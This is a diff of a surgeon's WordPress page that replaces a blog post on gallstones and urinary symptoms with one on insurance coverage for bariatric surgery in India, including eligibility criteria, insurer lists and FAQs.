-<li>Nausea and vomiting after meals.</li>
-
-
-
-<li>Indigestion, bloating, or gas, especially after fatty foods.</li>
-
-
-
-<li>Fever, chills, and jaundice in cases of gallbladder infection.</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">Do Gallstones Really Cause Urinary Problems?</h3>
-
-
-
-<p>When patients complain of urinary problems like frequent urination, burning sensation, or blood in urine, <strong><a href="/which-size-of-gallbladder-stone-is-dangerous/">gallstones</a></strong> are not usually the first cause doctors suspect. This is because gallstones are located in the gallbladder, which is part of the digestive system, not the urinary tract.</p>
-
-
-
-<p>However, there are some reasons why patients may think gallstones and urinary issues are related:</p>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Referred Pain</strong>: Gallstone pain often radiates to the lower abdomen and back, making it feel like bladder or kidney pain.</li>
-
-
-
-<li><strong>Abdominal Pressure</strong>: A swollen or inflamed gallbladder can create a sense of heaviness, which may mimic urinary discomfort.</li>
-
-
-
-<li><strong>General Symptoms</strong>: Fatigue, fever, or nausea caused by gallstones may overlap with those seen in urinary tract infections.</li>
-</ul>
-
-
-
-<p>So, to answer the question <em>“<strong><a href="/do-gallstones-cause-urinary-problems/">do gallstones cause urinary problems</a></strong>?”</em>: gallstones do not directly cause urinary problems, but their symptoms can be easily confused with those of urinary conditions.</p>
-
-
-
-<h3 class="wp-block-heading">Gallstones and UTI: What’s the Connection?</h3>
-
-
-
-<figure class="wp-block-image size-full"><img decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1.png" alt="Gallstones and UTI" class="wp-image-2530" srcset="/wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1.png 1024w, /wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1-300x300.png 300w, /wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1-150x150.png 150w, /wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
-
-
-
-<p>The <strong><a href="https://en.wikipedia.org/wiki/Urinary_tract_infection" target="_blank" rel="noopener">urinary tract</a></strong> and gallbladder are separate systems, but complications from gallstones can sometimes increase the risk of infections. For example:</p>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Severe gallbladder infection (cholecystitis)</strong> may weaken the body’s immune system, making urinary tract infections (UTIs) more likely.</li>
-
-
-
-<li><strong>Gallstone-related pain</strong> in the lower abdomen may be misinterpreted as UTI pain, leading to confusion.</li>
-
-
-
-<li>Rarely, gallstones causing systemic infection can spread bacteria into the bloodstream, indirectly affecting the urinary tract.</li>
-</ul>
-
-
-
-<p>Some patients ask, <em>“can gallstones cause UTI?”</em> or <em>“can gallstones cause UTI symptoms?”</em>. The answer is that gallstones themselves don’t infect the urinary tract, but the complications they create may indirectly make UTIs more likely or cause overlapping symptoms such as:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Burning during urination.</li>
-
-
-
-<li>Urinary urgency or frequency.</li>
-
-
-
-<li>Discomfort in the lower abdomen.</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">Can Gallstones Cause Blood in Urine?</h3>
-
-
-
-<p>One of the most common concerns patients raise is <em>“<strong><a href="/do-gallstones-cause-urinary-problems/">can gallstones cause blood in urine</a></strong>?”</em>. Medically, gallstones are not directly linked to blood in urine because they affect the gallbladder and bile ducts, not the urinary system. However, certain situations can create confusion:</p>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Referred Pain</strong> → Gallbladder pain radiates to the abdomen and back, sometimes making patients think it is coming from the urinary tract.</li>
-
-
-
-<li><strong>Co-existing Conditions</strong> → A person may have both gallstones and urinary tract issues such as kidney stones or infections, which can cause blood in urine.</li>
-
-
-
-<li><strong>Infection Spread</strong> → In rare cases, severe gallbladder infections may weaken the body’s defenses, making the urinary tract prone to infection, which may then cause hematuria (blood in urine).</li>
-</ul>
-
-
-
-<p>So, gallstones alone do not cause blood in urine, but complications from gallstones or parallel urinary conditions may explain the overlap.</p>
-
-
-
-<h3 class="wp-block-heading">Gallstones and Kidney Infections: Is There a Link?</h3>
-
-
-
-<figure class="wp-block-image size-full"><img loading="lazy" decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu.png" alt="Gallstones and Kidney Infections" class="wp-image-2532" srcset="/wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu.png 1024w, /wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu-300x300.png 300w, /wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu-150x150.png 150w, /wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
-
-
-
-<p>Another common query is <em>“can gallstones cause kidney infection?”</em>. While gallstones do not directly infect the kidneys, they may contribute indirectly:</p>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Systemic Infection</strong> → Severe gallbladder infections can spread bacteria in the bloodstream, increasing the risk of kidney infection in vulnerable patients.</li>
-
-
-
-<li><strong>Immune Weakness</strong> → Frequent gallbladder attacks and ongoing inflammation may weaken the immune system, making the body more susceptible to urinary tract or kidney infections.</li>
-
-
-
-<li><strong>Misdiagnosis</strong> → Gallstone pain in the abdomen may sometimes feel like kidney infection pain, especially if the discomfort radiates to the back.</li>
-</ul>
-
-
-
-<h4 class="wp-block-heading"><strong>Key Difference</strong>:</h4>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Gallstones</strong> → Cause digestive issues (bloating, fatty food intolerance, abdominal pain).</li>
-
-
-
-<li><strong>Kidney infections</strong> → Cause urinary issues (burning, blood in urine, fever, painful urination).</li>
-</ul>
-
-
-
-<p>Even though gallstones don’t directly cause kidney infections, the confusion of overlapping symptoms makes medical evaluation necessary.</p>
-
-
-
-<h3 class="wp-block-heading">Treatment Options for Gallstones and Urinary Problems</h3>
-
-
-
-<p>Managing gallstones depends on their size, symptoms, and complications. If gallstones are silent, no treatment may be required. But when they cause repeated pain or confusion with urinary problems, active treatment is needed.</p>
-
-
-
-<p><strong>Treatment approaches for gallstones include:</strong></p>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Lifestyle and diet changes</strong> → Avoid fatty and fried foods, eat smaller meals.</li>
-
-
-
-<li><strong>Medications</strong> → Rarely used, may dissolve small cholesterol stones but not always effective.</li>
-
-
-
-<li><strong>Surgery (<a href="/services/gallbladder-surgeon-in-delhi/">Cholecystectomy</a>)</strong> → The most common and permanent solution. Performed either laparoscopically (minimally invasive) or through open surgery.</li>
-</ul>
-
-
-
-<p>If urinary problems are present alongside gallstones, doctors also check for UTIs, kidney stones, or bladder infections. Antibiotics, pain relief medicines, or urological procedures may be recommended depending on the case.</p>
-
-
-
-<style>
-.cta-box {
-  background: #0d1b2a;
-  color: #fff;
-  text-align: center;
-  padding: 40px 20px;
-  border-radius: 10px;
-  position: relative;
-  font-family: Arial, sans-serif;
-}
-
-.cta-box h2 {
-  font-size: 26px;
-  margin-bottom: 20px;
-  color: #ffffff; /* White heading */
-}
-
-.cta-buttons {
-  display: flex;
-  justify-content: center;
-  gap: 15px;
-  flex-wrap: wrap;
-}
-
-.cta-buttons a {
-  display: flex;
-  align-items: center;
-  gap: 8px;
-  background: #1b263b;
-  color: #fff;
-  padding: 12px 20px;
-  text-decoration: none;
-  border-radius: 6px;
-  font-size: 16px;
-  font-weight: bold;
-  transition: 0.3s;
-}
-
-.cta-buttons a:hover {
-  background: #0077b6;
-}
-
-.cta-buttons img {
-  width: 22px;
-  height: 22px;
-}
-</style>
-
-<div class="cta-box">
-  <h2>Experience Advanced Gallbladder Surgery With Dr. Pawanindra Lal!</h2>
-  <div class="cta-buttons">
-    <!-- Callback with Red Phone Icon -->
-    <a href="tel:9891209609">
-      <img decoding="async" src="https://cdn-icons-png.flaticon.com/512/724/724664.png" alt="Callback Icon"> Request Callback
-    </a>
-    <!-- WhatsApp -->
-    <a href="https://wa.me/9891209609" target="_blank" style="background:#25D366;" rel="noopener">
-      <img decoding="async" src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp"> Chat on WhatsApp
+<p>Bariatric surgery has become one of the most effective treatments for people struggling with severe obesity and related health problems. However, one of the biggest questions patients ask before planning the procedure is: <strong>is bariatric surgery covered by insurance?</strong></p>
+
+
+
+<p>The answer is yes—but with conditions. In India, insurance companies have gradually started recognizing obesity as a serious medical condition rather than just a cosmetic concern. Because of this shift, <strong>bariatric surgery insurance coverage</strong> is now included in many health insurance policies. However, approval depends on factors like medical necessity, BMI level, and policy terms.</p>
+
+
+
+<p>If you are planning to undergo weight-loss surgery or consult a <strong><a href="/services/bariatric-surgeon-in-delhi/">Bariatric Surgeon in Delhi</a></strong>, it is important to understand how insurance works so you can avoid unexpected costs.</p>
+
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title></title>
+  <style>
+    .pigmentation-cta-box {
+      background: linear-gradient(to right, #f3e5f5, #ffffff) !important;
+      padding: 45px 25px !important;
+      text-align: center !important;
+      border-radius: 18px !important;
+      box-shadow: 0 6px 18px rgba(0, 0, 0, 0.1) !important;
+      max-width: 720px !important;
+      margin: 50px auto !important;
+      font-family: 'Segoe UI', sans-serif !important;
+    }
+
+    .pigmentation-cta-title {
+      font-size: 30px !important;
+      color: #6a1b9a !important;
+      margin-bottom: 18px !important;
+      font-weight: bold !important;
+    }
+
+    .pigmentation-cta-text {
+      font-size: 19px !important;
+      color: #4a4a4a !important;
+      margin-bottom: 30px !important;
+      line-height: 1.7 !important;
+    }
+
+    .pigmentation-cta-button {
+      background-color: #8e24aa !important;
+      color: #ffffff !important;
+      text-decoration: none !important;
+      padding: 16px 36px !important;
+      border-radius: 8px !important;
+      font-size: 18px !important;
+      font-weight: 600 !important;
+      transition: background 0.3s ease-in-out !important;
+      display: inline-block !important;
+    }
+
+    .pigmentation-cta-button:hover {
+      background-color: #6a1b9a !important;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="pigmentation-cta-box">
+    <h2 class="pigmentation-cta-title">Is Bariatric Surgery Covered by Insurance?</h2>
+    <p class="pigmentation-cta-text">
+    Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options.
+    </p>
+    <a class="pigmentation-cta-button" href="/contact-us/" target="_blank">
+      Book Your Appointment Today
     </a>
   </div>
-</div>
+
+</body>
+</html>
 
 
 
-<h3 class="wp-block-heading">Final Thoughts</h3>
+<h2 class="wp-block-heading">Understanding Bariatric Surgery</h2>
 
 
 
-<p>So, <em>do gallstones cause urinary problems?</em> — Not directly. Gallstones primarily affect the digestive system, but their pain patterns and complications can overlap with urinary issues. This overlap often confuses patients, leading them to believe gallstones are behind UTI-like symptoms, blood in urine, or kidney infections.</p>
+<p>Bariatric surgery refers to a group of surgical procedures that help people lose weight by altering the digestive system. These surgeries either reduce the size of the stomach or change how food is absorbed in the body.</p>
 
 
 
-<p>While gallstones themselves don’t cause urinary tract infections or kidney disease, they can indirectly contribute by weakening the immune system, spreading infection, or simply mimicking urinary symptoms. The best approach is accurate diagnosis and timely treatment.</p>
+<p>It is not just a cosmetic procedure—it is a medically recommended treatment for obesity, especially when lifestyle changes like diet and exercise do not work.</p>
 
 
 
-<p>If you are experiencing symptoms such as abdominal pain, indigestion, fever, or urinary complaints, don’t ignore them. Seek guidance from a trusted expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong>, who has extensive experience managing gallbladder conditions. With the right care, gallstones and related discomfort can be treated effectively, restoring health and peace of mind.</p>
+<h3 class="wp-block-heading">Common Types of Bariatric Surgery</h3>
 
 
 
-<h3 class="wp-block-heading">Frequently Asked Questions</h3>
+<ul class="wp-block-list">
+<li>Gastric bypass surgery</li>
+
+
+
+<li>Sleeve gastrectomy</li>
+
+
+
+<li>Adjustable gastric banding</li>
+
+
+
+<li>Biliopancreatic diversion</li>
+</ul>
+
+
+
+<p>These procedures help in significant weight loss and also improve conditions such as diabetes, high blood pressure, and sleep apnea.</p>
+
+
+
+<h2 class="wp-block-heading">Is Bariatric Surgery Covered by Insurance in India?</h2>
+
+
+
+<p>Yes,  bariatric surgery is covered by insurance in India is no longer a confusing question. Most modern health insurance policies now provide coverage for bariatric surgery—but only when it is medically necessary.</p>
+
+
+
+<p>Insurance companies do not approve surgery for aesthetic or cosmetic weight loss. Instead, they consider it a treatment for serious health risks caused by obesity.</p>
+
+
+
+<p>So, while health insurance for bariatric surgery is available, it is not automatically granted. You must meet specific eligibility criteria.</p>
+
+
+
+<h2 class="wp-block-heading">Conditions for Bariatric Surgery Insurance Coverage</h2>
+
+
+
+<p>To qualify for <strong>bariatric surgery insurance coverage</strong>, you need to fulfill certain medical and policy-related conditions.</p>
+
+
+
+<h3 class="wp-block-heading">1. Body Mass Index (BMI)</h3>
+
+
+
+<ul class="wp-block-list">
+<li>BMI of 40 or higher</li>
+
+
+
+<li>BMI of 35 or higher with obesity-related conditions</li>
+</ul>
+
+
+
+<h3 class="wp-block-heading">2. Medical Necessity</h3>
+
+
+
+<p>Your doctor must confirm that:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Surgery is required for your health</li>
+
+
+
+<li>Other weight-loss methods have failed</li>
+</ul>
+
+
+
+<h3 class="wp-block-heading">3. Age Criteria</h3>
+
+
+
+<ul class="wp-block-list">
+<li>Usually, the patient must be at least 18 years old</li>
+</ul>
+
+
+
+<h3 class="wp-block-heading">4. Proper Documentation</h3>
+
+
+
+<p>You must provide:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Medical reports</li>
+
+
+
+<li>Diagnostic tests</li>
+
+
+
+<li>History of weight-loss attempts</li>
+</ul>
+
+
+
+<h2 class="wp-block-heading">Waiting Period for Insurance Coverage</h2>
+
+
+
+<p>Even if your policy includes <strong>bariatric surgery insurance coverage</strong>, you cannot claim it immediately.</p>
+
+
+
+<h3 class="wp-block-heading">Common Waiting Periods</h3>
+
+
+
+<ul class="wp-block-list">
+<li>Initial waiting period: Around 30 days</li>
+
+
+
+<li>Pre-existing diseases: 1–3 years</li>
+
+
+
+<li>Specific surgery waiting period: Up to 2–3 years</li>
+</ul>
+
+
+
+<p>This means planning is very important if you are considering surgery.</p>
+
+
+
+<h2 class="wp-block-heading">What is Not Covered?</h2>
+
+
+
+<p>Insurance policies have exclusions, and it is important to understand them clearly.</p>
+
+
+
+<h3 class="wp-block-heading">Common Exclusions Include:</h3>
+
+
+
+<ul class="wp-block-list">
+<li>Cosmetic weight-loss procedures</li>
+
+
+
+<li>Claims made during the waiting period</li>
+
+
+
+<li>Undisclosed pre-existing conditions</li>
+
+
+
+<li>Obesity caused by drugs or untreated hormonal disorders</li>
+</ul>
+
+
+
+<p>Procedures like <a href="https://en.wikipedia.org/wiki/Liposuction" target="_blank" rel="noopener">liposuction</a> are not covered because they are considered cosmetic.</p>
+
+
+
+<h2 class="wp-block-heading">Insurance Providers That Cover Bariatric Surgery</h2>
+
+
+
+<p>Several insurance companies and third-party administrators (TPAs) in India offer <strong>bariatric surgery insurance coverage</strong> under eligible policies.</p>
+
+
+
+<h3 class="wp-block-heading">Major Insurance Companies</h3>
+
+
+
+<ul class="wp-block-list">
+<li>Bajaj Allianz General Insurance Co Ltd</li>
+
+
+
+<li>Cholamandalam MS General Insurance Co Ltd</li>
+
+
+
+<li>Manipal Cigna Health Insurance Company</li>
+
+
+
+<li>Future Generali India Insurance Company Limited</li>
+
+
+
+<li>HDFC ERGO General Insurance Co Ltd</li>
+
+
+
+<li>IFFCO Tokyo General Insurance Co Ltd</li>
+
+
+
+<li>ICICI Lombard General Insurance Co Ltd</li>
+
+
+
+<li>Liberty Videocon General Insurance Company Limited</li>
+
+
+
+<li>Niva Bupa Health Insurance Company Ltd</li>
+
+
+
+<li>Reliance General Insurance Co Ltd</li>
+
+
+
+<li>Care Health Insurance Limited</li>
+
+
+
+<li>Royal Sundaram Alliance Insurance Co Ltd</li>
+
+
+
+<li>SBI General Insurance Company Limited</li>
+
+
+
+<li>TATA AIG General Insurance Co Ltd</li>
+
+
+
+<li>The New India Assurance Co Ltd</li>
+
+
+
+<li>The Oriental Insurance Co Ltd</li>
+
+
+
+<li>United India Insurance Co Ltd</li>
+
+
+
+<li>Universal Sompo General Insurance Co Ltd</li>
+</ul>
+
+
+
+<h3 class="wp-block-heading">TPAs (Third-Party Administrators)</h3>
+
+
+
+<ul class="wp-block-list">
+<li>VOLO Health Insurance TPA Limited</li>
+
+
+
+<li>Ericson TPA Healthcare Pvt Ltd</li>
+
+
+
+<li>Family Health Plan TPA Ltd</li>
+
+
+
+<li>Genins India TPA Ltd</li>
+
+
+
+<li>Good Health TPA Services Ltd</li>
+
+
+
+<li>Health India TPA Services Private Limited</li>
+
+
+
+<li>Health Insurance TPA Of India Ltd</li>
+
+
+
+<li>Heritage Health TPA Pvt Ltd</li>
+
+
+
+<li>Medi Assist India TPA Pvt Ltd</li>
+
+
+
+<li>Medicare TPA Services India Pvt Ltd</li>
+
+
+
+<li>Medsave Health Care TPA Ltd</li>
+
+
+
+<li>MD India Healthcare TPA Services Pvt Ltd</li>
+
+
+
+<li>Paramount Health Services TPA Pvt Ltd</li>
+
+
+
+<li>Park Mediclaim TPA Private Ltd</li>
+
+
+
+<li>Safeway TPA Services Pvt Ltd</li>
+
+
+
+<li>Spurthi Meditech TPA Solutions Pvt Ltd</li>
+
+
+
+<li>Sri Gokulam Health Services TPA Pvt Ltd</li>
+
+
+
+<li>Vidal Health TPA Private Limited</li>
+</ul>
+
+
+
+<h2 class="wp-block-heading">Cost of Bariatric Surgery and Insurance Benefits</h2>
+
+
+
+<p>The cost of bariatric surgery in India typically ranges from ₹2 lakh to ₹5 lakh or more, depending on the hospital and procedure.</p>
+
+
+
+<p>With health insurance for bariatric surgery, you can benefit in several ways:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Reduced financial burden</li>
+
+
+
+<li>Access to better hospitals and surgeons</li>
+
+
+
+<li>Cashless treatment in network hospitals</li>
+
+
+
+<li>Lower out-of-pocket expenses</li>
+</ul>
+
+
+
+<h2 class="wp-block-heading">How to Get Insurance Approval</h2>
+
+
+
+<p>Getting approval for bariatric surgery requires proper planning.</p>
+
+
+
+<h3 class="wp-block-heading">Step-by-Step Process</h3>
+
+
+
+<h4 class="wp-block-heading">1. Choose the Right Policy</h4>
+
+
+
+<p>Make sure your insurance plan includes obesity treatment.</p>
+
+
+
+<h4 class="wp-block-heading">2. Consult a Specialist</h4>
+
+
+
+<p>A qualified expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong> can evaluate your condition and guide you.</p>
+
+
+
+<h4 class="wp-block-heading">3. Gather Documents</h4>
+
+
+
+<p>Prepare:</p>
+
+
+
+<ul class="wp-block-list">
+<li>BMI records</li>
+
+
+
+<li>Medical reports</li>
+
+
+
+<li>Previous treatment history</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">4. Apply for Pre-Authorization</h4>
+
+
+
+<p>Inform your insurance provider before surgery and get approval.</p>
+
+
+
+<h4 class="wp-block-heading">5. Submit the Claim</h4>
+
+
+
+<p>Provide hospital bills and discharge summary after surgery.</p>
+
+
+
+<h2 class="wp-block-heading">Reasons Why Insurance Claims Get Rejected</h2>
+
+
+
+<p>Even if your policy includes coverage, claims can be denied due to:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Lack of medical necessity</li>
+
+
+
+<li>BMI below the required level</li>
+
+
+
+<li>Incomplete documentation</li>
+
+
+
+<li>Policy exclusions</li>
+
+
+
+<li>Waiting period not completed</li>
+</ul>
+
+
+
+<h2 class="wp-block-heading">Tips to Choose the Right Insurance Plan</h2>
+
+
+
+<p>Before buying a policy, consider:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Coverage for obesity treatment</li>
+
+
+
+<li>Waiting period duration</li>
+
+
+
+<li>Network hospitals</li>
+
+
+
+<li>Claim settlement ratio</li>
+
+
+
+<li>Exclusions and sub-limits</li>
+</ul>
+
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title></title>
+  <style>
+    .pigmentation-cta-box {
+      background: linear-gradient(to right, #f3e5f5, #ffffff) !important;
+      padding: 45px 25px !important;
+      text-align: center !important;
+      border-radius: 18px !important;
+      box-shadow: 0 6px 18px rgba(0, 0, 0, 0.1) !important;
+      max-width: 720px !important;
+      margin: 50px auto !important;
+      font-family: 'Segoe UI', sans-serif !important;
+    }
+
+    .pigmentation-cta-title {
+      font-size: 30px !important;
+      color: #6a1b9a !important;
+      margin-bottom: 18px !important;
+      font-weight: bold !important;
+    }
+
+    .pigmentation-cta-text {
+      font-size: 19px !important;
+      color: #4a4a4a !important;
+      margin-bottom: 30px !important;
+      line-height: 1.7 !important;
+    }
+
+    .pigmentation-cta-button {
+      background-color: #8e24aa !important;
+      color: #ffffff !important;
+      text-decoration: none !important;
+      padding: 16px 36px !important;
+      border-radius: 8px !important;
+      font-size: 18px !important;
+      font-weight: 600 !important;
+      transition: background 0.3s ease-in-out !important;
+      display: inline-block !important;
+    }
+
+    .pigmentation-cta-button:hover {
+      background-color: #6a1b9a !important;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="pigmentation-cta-box">
+    <h2 class="pigmentation-cta-title">Is Bariatric Surgery Covered by Insurance?</h2>
+    <p class="pigmentation-cta-text">
+    Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options.
+    </p>
+    <a class="pigmentation-cta-button" href="/contact-us/" target="_blank">
+      Book Your Appointment Today
+    </a>
+  </div>
+
+</body>
+</html>
+
+
+
+<h2 class="wp-block-heading">Final Thoughts</h2>
+
+
+
+<p>So, is bariatric surgery covered by insurance? Yes, it is—but only when certain medical and policy conditions are met. In India, awareness about obesity as a serious health issue is growing, and insurance companies are adapting accordingly. This has made bariatric surgery insurance coverage more accessible than before.</p>
+
+
+
+<p>If you are considering surgery, consulting a qualified <strong><a href="/services/bariatric-surgeon-in-delhi/">Bariatric Surgeon in Delhi</a></strong> can help you understand your eligibility and guide you through the entire process.</p>
+
+
+
+<h2 class="wp-block-heading">Frequently Asked Questions</h2>
 
 
 <div id="rank-math-faq" class="rank-math-block">
 <div class="rank-math-list ">
-<div id="faq-question-1758185031872" class="rank-math-list-item">
-<h3 class="rank-math-question ">Do Gallstones directly cause urinary problems?</h3>
+<div id="faq-question-1777458460844" class="rank-math-list-item">
+<h3 class="rank-math-question ">Is bariatric surgery covered by insurance?</h3>
 <div class="rank-math-answer ">
 
-<p>No, gallstones affect the gallbladder, not the urinary system. But symptoms may overlap, leading to confusion.</p>
+<p>Yes, most health insurance policies cover it if it is medically necessary.</p>
 
 </div>
 </div>
-<div id="faq-question-1758185057178" class="rank-math-list-item">
-<h3 class="rank-math-question ">Can Gallstones cause UTI?</h3>
+<div id="faq-question-1777458476967" class="rank-math-list-item">
+<h3 class="rank-math-question ">What is the BMI requirement?</h3>
 <div class="rank-math-answer ">
 
-<p>Gallstones don’t directly cause UTI, but severe infection from gallstones can weaken immunity, making UTIs more likely.</p>
+<p>Usually:<br />BMI ≥ 40, or<br />BMI ≥ 35 with health conditions</p>
 
 </div>
 </div>
-<div id="faq-question-1758185073107" class="rank-math-list-item">
-<h3 class="rank-math-question ">Can Gallstones cause blood in urine?</h3>
+<div id="faq-question-1777458489753" class="rank-math-list-item">
+<h3 class="rank-math-question ">Does insurance cover the full cost?</h3>
 <div class="rank-math-answer ">
 
-<p>Not directly. Blood in urine is usually due to kidney stones or UTIs. But co-existing conditions may create overlap.</p>
+<p>Not always. It depends on your policy and coverage limits.</p>
 
 </div>
 </div>
-<div id="faq-question-1758185090078" class="rank-math-list-item">
-<h3 class="rank-math-question ">What is the best treatment for Gallstones?</h3>
+<div id="faq-question-1777458501284" class="rank-math-list-item">
+<h3 class="rank-math-question ">Is bariatric surgery considered cosmetic?</h3>
 <div class="rank-math-answer ">
 
-<p>Surgery (cholecystectomy) is the most reliable treatment, especially for recurrent symptoms.</p>
+<p>No, when done for health reasons, it is a medical treatment.</p>
 
 </div>
 </div>
-<div id="faq-question-1758185119133" class="rank-math-list-item">
-<h3 class="rank-math-question ">How do I know if my pain is from gallstones or a urinary problem?</h3>
+<div id="faq-question-1777458524618" class="rank-math-list-item">
+<h3 class="rank-math-question ">Can insurance claims be rejected?</h3>
 <div class="rank-math-answer ">
 
-<p>Gallstones cause pain after fatty meals and in the upper abdomen, while urinary problems cause burning urination, frequent urination, or hematuria.</p>
+<p>Yes, if the eligibility criteria are not met or the documents are incomplete.</p>
+
+</div>
+</div>
+<div id="faq-question-1777458530274" class="rank-math-list-item">
+<h3 class="rank-math-question ">Should I consult a specialist before applying?</h3>
+<div class="rank-math-answer ">
+
+<p>Yes, consulting an expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong> helps improve approval chances and ensures proper guidance.</p>
 
 </div>
 </div>
@@ -1172,14 +1470,14 @@ class="post-2517 post type-post status-publish format-standard has-post-thumbnai
 </article><!-- #post-## -->
 
 <nav class="navigation post-navigation" aria-label="Posts">
-				<div class="nav-links"><div class="nav-previous"><a title="How to Sleep After Gallbladder Surgery? {Easy Tips}" href="/how-to-sleep-after-gallbladder-surgery/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div><div class="nav-next"><a title="How to Sleep After Thyroid Surgery?" href="/how-to-sleep-after-thyroid-surgery/" rel="next">Next Post <span class="ast-right-arrow" aria-hidden="true">&rarr;</span></a></div></div>
+				<div class="nav-links"><div class="nav-previous"><a title="How to Prevent Hernia?  {Surgeon&#039;s Guide}" href="/how-to-prevent-hernia/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div></div>
 		</nav>		<div id="comments" class="comments-area comment-form-position-below ">
 	
 	
 	
 	
 		<div id="respond" class="comment-respond">
-		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/do-gallstones-cause-urinary-problems/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
+		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/is-bariatric-surgery-covered-by-insurance/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
 			<p class="comment-form-author ast-grid-common-col ast-width-lg-33 ast-width-md-4 ast-float">
 				<label for="author" class="screen-reader-text">Name*</label>
 				<input id="author" name="author" type="text"
@@ -1203,7 +1501,7 @@ class="post-2517 post type-post status-publish format-standard has-post-thumbnai
 		</p>
 		</div>
 <p class="comment-form-cookies-consent"><input id="wp-comment-cookies-consent" name="wp-comment-cookies-consent" type="checkbox" value="yes" /> <label for="wp-comment-cookies-consent">Save my name, email, and website in this browser for the next time I comment.</label></p>
-<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2517' id='comment_post_ID' />
+<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2758' id='comment_post_ID' />
 <input type='hidden' name='comment_parent' id='comment_parent' value='0' />
 </p></form>	</div><!-- #respond -->
 	
@@ -1230,7 +1528,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 							<aside
 		class="footer-widget-area widget-area site-footer-focus-item footer-widget-area-inner" data-section="sidebar-widgets-footer-widget-3" aria-label="Footer Widget 3" role="region"		>
 			<section id="block-19" class="widget widget_block widget_media_image">
-<figure class="wp-block-image size-full is-resized"><img loading="lazy" decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
